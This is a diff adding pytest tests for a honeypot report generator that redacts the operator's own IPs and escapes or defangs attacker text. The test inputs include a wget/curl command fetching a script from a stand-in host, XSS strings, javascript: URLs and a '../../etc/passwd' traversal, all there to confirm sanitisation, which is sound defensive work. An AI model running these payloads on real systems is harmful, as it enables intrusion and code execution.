@@ -1,0 +1,293 @@
+import re
+import shutil
+from pathlib import Path
+
+import pandas as pd
+import pytest
+
+from analysis.load import MARKERS, load_events
+from analysis.report import _TECH, MARKER_LOGINS, baseline, build_report, honeypot_ips, marker_ips, safe, scrub, tty_path
+
+FIXTURE = Path(__file__).parent / "fixtures/cowrie_events.jsonl"
+T = pd.Timestamp("2026-12-05T10:00:00Z")
+
+
+def _ips(labels=("known_malicious",)):
+    return pd.DataFrame([{
+        "ip": f"198.51.100.{i}", "asn": 64500 + i, "country": "NL", "as_name": "EXAMPLE-AS", "label": lab,
+        "label_sources": ["greynoise"], "sessions": 1, "first_seen": T, "last_seen": T, "returns": 0,
+        "max_gap_hours": 0.0, "scanned_ports": [],
+    } for i, lab in enumerate(labels, 1)])
+
+
+def _sessions(rows):
+    base = {"session": "s", "src_ip": "198.51.100.1", "start": T, "end": T, "client_version": "SSH-2.0-Go",
+            "hassh": "h", "logins": [("root", "123456", False)], "commands": [], "ttylog": None,
+            "tty_duplicate": False, "is_validation": False, "validation_label": None,
+            "campaign_id": "Cabc12345", "techniques": ["T1110.001"],
+            "actor_label": "no_interaction", "actor_confidence": "high"}
+    return pd.DataFrame([{**base, "session": f"s{i}", **r} for i, r in enumerate(rows)])
+
+
+def _campaigns(**kw):
+    row = {"campaign_id": "Cabc12345", "kind": "login", "hassh": "h", "client_version": "SSH-2.0-Go",
+           "sessions": 1, "ips": 1, "first_seen": T, "last_seen": T, "top_usernames": ["root"],
+           "shared_credential_lists": [], "techniques": ["T1110.001"], "example_commands": []}
+    return pd.DataFrame([{**row, **kw}])
+
+
+def _scans():
+    return pd.DataFrame([{"srcaddr": "198.51.100.1", "ports": [2375, 6379], "first_seen": T, "last_seen": T,
+                          "packets": 4, "rejected": 2}])
+
+
+def _report(sessions=None, ips=None, campaigns=None, **kw):
+    return build_report(**kw,
+        baseline={"seconds_to_first_login_attempt": 30.0, "attempts_24h": 3, "distinct_ips_24h": 1},
+        ips=_ips() if ips is None else ips, scans=_scans(),
+        sessions=_sessions([{}]) if sessions is None else sessions,
+        campaigns=_campaigns() if campaigns is None else campaigns, td_sha="0123abc")
+
+
+def test_scrub_removes_own_ip_and_account():
+    text = "from 203.0.113.7 in arn:aws:iam::999988887777:role/x, not 203.0.113.70 or 1999988887777"
+    out = scrub(text, "203.0.113.7", "999988887777")
+    assert "203.0.113.7 " not in out and "999988887777:" not in out
+    assert out.count("[REDACTED]") == 2
+    assert "203.0.113.70" in out and "1999988887777" in out  # longer numbers are not touched
+    assert scrub(text, None, None) == text
+
+
+def test_scrub_catches_own_ip_after_defang():
+    # The report defangs every IP, so the final text holds the escaped form, not the raw one.
+    out = scrub(f"seen from {safe('203.0.113.7')} and {safe('203.0.113.70')}", "203.0.113.7", None)
+    assert out.count("[REDACTED]") == 1
+    assert "70" in out
+
+
+def test_scrub_own_ip_next_to_a_dot():
+    for text in ("ping 203.0.113.7.", "x.203.0.113.7", f"ping {safe('203.0.113.7.')}", safe("x.203.0.113.7")):
+        assert "[REDACTED]" in scrub(text, "203.0.113.7", None), text
+    for longer in ("203.0.113.7.5", "5.203.0.113.7", safe("203.0.113.7.5"), safe("5.203.0.113.7")):
+        assert "[REDACTED]" not in scrub(longer, "203.0.113.7", None), longer
+
+
+def test_scrub_takes_a_list_of_own_ips():
+    out = scrub("a 203.0.113.7 b 198.51.100.9 c 198.51.100.10", "203.0.113.7, 198.51.100.9", None)
+    assert out.count("[REDACTED]") == 2 and "198.51.100.10" in out
+
+
+def test_scrub_leading_zeros_and_account_separators():
+    assert scrub("from 203.000.113.007", "203.0.113.7", None) == "from [REDACTED]"
+    for form in ("9999-8888-7777", "9999 8888 7777", "999988887777"):
+        assert scrub(f"acct {form} end", None, "999988887777") == "acct [REDACTED] end", form
+    assert "[REDACTED]" not in scrub("19999-8888-7777", None, "999988887777")
+
+
+def test_safe_normalizes_unicode_tricks():
+    assert safe("evil\uff0ecom") == "evil\\[.\\]com"                # fullwidth dot
+    assert safe("ht\u200btp://x").startswith("hxxp")                 # zero-width space inside the scheme
+    for ch in ("\u202e", "\u2028", "\u2029", "\ufeff"):             # RTL override, line/paragraph separator, BOM
+        assert ch not in safe(f"a{ch}b")
+
+
+def test_safe_defangs_every_scheme():
+    # A scheme glued to a digit or _ (no word boundary) and a dotless decimal-IP host must not autolink.
+    for raw in ("1https://3232235777/x", "_http://3232235777/x", "HtTpS://x", "gopher://x", "ftp://x"):
+        out = safe(raw)
+        assert "://" not in out and not re.search(r"(?i)https?:", out), (raw, out)
+    for raw in ("javascript:alert(1)", "JaVaScRiPt:x", "vbscript:x", "data:text/html,x"):
+        assert not re.search(r"(?i)(javascript|vbscript|data):", safe(raw)), raw
+
+
+def test_campaign_fields_escaped():
+    out = _report(campaigns=_campaigns(campaign_id="C<b>x</b>|y", kind="**k**", techniques=["T1<i>|z"]))
+    for bad in ("<b>", "<i>", "**k**", "x</b>|y", "T1<i>|z"):
+        assert bad not in out, bad
+
+
+def test_valid_technique_ids_print_raw():
+    out = _report(campaigns=_campaigns(techniques=["T1110.001", "T1059"]))
+    assert "T1110.001" in out and "T1059" in out
+    assert _TECH.fullmatch("T\u0661\u0661\u0661\u0660") is None  # non-ASCII digits are not an ID
+    for bad in ("T1110.001\n", "T1110.001.evil.com"):
+        out = _report(campaigns=_campaigns(techniques=[bad]))
+        assert bad not in out, bad
+        assert "evil.com" not in out
+
+
+def test_numeric_and_time_fields_fail_closed():
+    for bad in ({"sessions": "<b>1</b>"}, {"ips": "1|2"}, {"first_seen": "<script>"}):
+        with pytest.raises((ValueError, TypeError)):
+            _report(campaigns=_campaigns(**bad))
+    bad_scans = pd.DataFrame([{"srcaddr": "198.51.100.1", "ports": ["22<b>"], "first_seen": T, "last_seen": T,
+                               "packets": 1, "rejected": 0}])
+    with pytest.raises(ValueError):
+        build_report(baseline={}, ips=_ips(), scans=bad_scans, sessions=_sessions([{}]),
+                     campaigns=_campaigns(), td_sha="x")
+
+
+def test_unknown_actor_labels_escaped():
+    out = _report(sessions=_sessions([{"actor_label": "<b>x|y", "actor_confidence": "**hi**"}]))
+    assert "<b>" not in out and "**hi**" not in out
+
+
+def test_safe_caps_long_fields():
+    out = safe("A" * 1000)
+    assert out.endswith("…") and "A" * 201 not in out and "A" * 200 in out
+
+
+def test_baseline_excludes_own_ips():
+    ev = pd.DataFrame([
+        {"eventid": "cowrie.login.failed", "timestamp": T + pd.Timedelta(seconds=5), "src_ip": "203.0.113.7", "username": "root"},
+        {"eventid": "cowrie.login.failed", "timestamp": T + pd.Timedelta(seconds=40), "src_ip": "b", "username": "root"},
+    ])
+    assert baseline(ev, T.isoformat(), my_ips={"203.0.113.7"})["seconds_to_first_login_attempt"] == 40.0
+
+
+def test_baseline_from_fixture(tmp_path):
+    shutil.copy(FIXTURE, tmp_path / "cowrie.json")
+    ev = load_events(str(tmp_path))
+    first = ev.loc[ev["eventid"].isin(["cowrie.login.failed", "cowrie.login.success"]), "timestamp"].min()
+    t0 = (first - pd.Timedelta(seconds=30)).isoformat()
+    b = baseline(ev, t0)
+    assert b["seconds_to_first_login_attempt"] == 30
+
+
+def test_baseline_skips_validation_logins():
+    ev = pd.DataFrame([
+        {"eventid": "cowrie.login.success", "timestamp": T + pd.Timedelta(seconds=5), "src_ip": "a", "username": "val-script"},
+        {"eventid": "cowrie.login.failed", "timestamp": T + pd.Timedelta(seconds=40), "src_ip": "b", "username": "root"},
+        {"eventid": "cowrie.login.failed", "timestamp": T + pd.Timedelta(hours=25), "src_ip": "c", "username": "root"},
+    ])
+    assert baseline(ev, T.isoformat(), my_ips={"a"}) == \
+        {"seconds_to_first_login_attempt": 40.0, "attempts_24h": 1, "distinct_ips_24h": 1}
+
+
+def test_baseline_excludes_marker_ips():
+    # An IP that tried an exact marker login is left out entirely, even if it is not in MY_IP:
+    # it may be an older operator IP from a validation or lock-down run.
+    ev = pd.DataFrame([
+        {"eventid": "cowrie.login.failed", "timestamp": T + pd.Timedelta(seconds=5), "src_ip": "x", "username": "val-script"},
+        {"eventid": "cowrie.login.failed", "timestamp": T + pd.Timedelta(seconds=7), "src_ip": "x", "username": "root"},
+        {"eventid": "cowrie.login.failed", "timestamp": T + pd.Timedelta(seconds=9), "src_ip": "y", "username": "val-zzz"},
+    ])
+    assert baseline(ev, T.isoformat(), my_ips={"a"}) == \
+        {"seconds_to_first_login_attempt": 9.0, "attempts_24h": 1, "distinct_ips_24h": 1}
+
+
+def test_marker_ips_are_exact_marker_logins_from_any_ip():
+    ev = pd.DataFrame([
+        {"eventid": "cowrie.login.success", "src_ip": "x", "username": "val-script"},
+        {"eventid": "cowrie.login.failed", "src_ip": "y", "username": "val-locked"},
+        {"eventid": "cowrie.login.failed", "src_ip": "z", "username": "val-zzz"},
+        {"eventid": "cowrie.command.input", "src_ip": "v", "username": "val-human"},
+        {"eventid": "cowrie.login.failed", "src_ip": "w", "username": "root"},
+    ])
+    assert marker_ips(ev) == {"x", "y"}
+    assert marker_ips(pd.DataFrame([{"eventid": "cowrie.session.connect", "src_ip": "x"}])) == set()
+
+
+def test_validation_table_shows_latest_session_per_marker():
+    out = _report(sessions=_sessions([
+        {"is_validation": True, "validation_label": "script", "start": T + pd.Timedelta(hours=1),
+         "actor_label": "script", "actor_confidence": "high"},
+        {"is_validation": True, "validation_label": "script", "start": T,
+         "actor_label": "human", "actor_confidence": "low"},
+    ]))
+    assert "likely script (high)" in out and "likely human (low)" not in out
+
+
+def test_limits_count_foreign_marker_ips_and_unrecorded_deploy():
+    out = _report(foreign_marker_ips=3)
+    limits = out.split("## Limits", 1)[1]
+    assert "tried a validation marker login: 3." in limits
+    assert "2026-12-03" in limits
+    assert "tried a validation marker login: 0." in _report().split("## Limits", 1)[1]
+
+
+def test_marker_logins_track_load_markers():
+    # A validation marker added only in load.py must still be dropped by the marker rule.
+    assert MARKERS < MARKER_LOGINS and MARKER_LOGINS - MARKERS == {"val-locked"}
+
+
+def test_report_states_zero_threatdefence_matches():
+    out = _report()
+    assert "ThreatDefence matches: 0" in out
+    assert "0123abc" in out
+
+
+def test_report_says_none_found_when_no_wild_humans_or_agents():
+    out = _report(sessions=_sessions([{"actor_label": "script", "actor_confidence": "high"}]))
+    assert "No humans or AI agents found in the wild." in out
+    found = _report(sessions=_sessions([{"actor_label": "human", "actor_confidence": "low"}]))
+    assert "No humans or AI agents found in the wild." not in found
+
+
+def test_actor_labels_printed_as_likely():
+    out = _report(sessions=_sessions([
+        {"actor_label": "script", "actor_confidence": "high"},
+        {"is_validation": True, "validation_label": "agent", "actor_label": "ai_agent", "actor_confidence": "low"},
+    ]))
+    assert "likely script (high)" in out and "likely ai_agent (low)" in out
+    bare = re.findall(r"(?<!likely )\b(script|ai_agent|human) \((high|low)\)", out)
+    assert bare == [], f"label printed without 'likely': {bare}"
+
+
+def test_attacker_text_escaped_and_defanged():
+    evil_cmd = "<script>alert(1)</script> | wget http://evil.example.com/x.sh; curl https://1.2.3.4/a"
+    evil_user = "**root**|`x`"
+    evil_pw = "pw\n# Injected heading\n<img src=x onerror=alert(1)>"
+    out = _report(
+        sessions=_sessions([{"logins": [(evil_user, evil_pw, False)], "commands": [evil_cmd]}]),
+        campaigns=_campaigns(kind="cmd", top_usernames=[evil_user], example_commands=[evil_cmd],
+                             shared_credential_lists=[f"{evil_user}:{evil_pw}"]))
+    for bad in ("<script", "<img", "http://", "https://", "evil.example.com", "1.2.3.4", "**root**", "`x`"):
+        assert bad not in out, bad
+    assert not any(line.lstrip().startswith("# Injected") for line in out.splitlines())
+    assert "hxxp[:]//evil[.]example[.]com" in safe("http://evil.example.com").replace("\\", "")
+    # Every campaigns-table row keeps the header's column count: no pipe got through.
+    rows = [l for l in out.splitlines() if l.startswith("| C")]
+    header = next(l for l in out.splitlines() if l.startswith("| campaign"))
+    assert rows and all(r.count(" | ") == header.count(" | ") for r in rows)
+
+
+def test_safe_strips_control_characters():
+    assert "\x1b" not in safe("a\x1b[31mred\x07") and "\x07" not in safe("a\x1b[31mred\x07")
+
+
+def test_safe_cut_leaves_no_partial_ip():
+    out = scrub(safe("A" * 190 + "203.0.113.7"), "203.0.113.7", None)
+    assert out.endswith("…") and "203" not in out and "113" not in out
+
+
+def test_safe_does_not_entity_encode_quotes():
+    out = safe("it's \"x\" & <b>")
+    assert "it's" in out and '"x"' in out and "&amp;" in out and "&lt;b&gt;" in out and "&#" not in out
+
+
+def test_scrub_marker_is_visible_markdown():
+    assert scrub("from 203.0.113.7", "203.0.113.7", None) == "from [REDACTED]"
+
+
+def test_honeypot_ips_from_every_deploy():
+    meta = {"launch_time": "x", "deploys": [
+        {"instance_id": "i-1", "launch_time": "x", "private_ip": "10.0.0.5", "public_ip": "203.0.113.5"},
+        {"instance_id": "i-2", "launch_time": "y", "private_ip": "10.0.0.6", "public_ip": None},
+    ]}
+    assert honeypot_ips(meta) == {"10.0.0.5", "203.0.113.5", "10.0.0.6"}
+    assert honeypot_ips(meta, private_only=True) == {"10.0.0.5", "10.0.0.6"}
+
+
+def test_tty_path_only_for_a_sha256_name():
+    name = "ab" * 32
+    assert tty_path(name) == f"data/tty/{name}"
+    for bad in (None, "", "../../etc/passwd", "AB" * 32, name + "/x", "ab" * 31, name + "\n"):
+        assert tty_path(bad) is None, bad
+
+
+def test_scrub_catches_dashed_hostnames():
+    for host, ip in (("ec2-203-0-113-7.compute-1.amazonaws.com", "203.0.113.7"), ("ip-10-42-0-5", "10.42.0.5")):
+        out = scrub(safe(host), ip, None)
+        assert "[REDACTED]" in out and "113" not in out.replace("compute", ""), (host, out)
+    assert "[REDACTED]" not in scrub(safe("ec2-203-0-113-70"), "203.0.113.7", None)
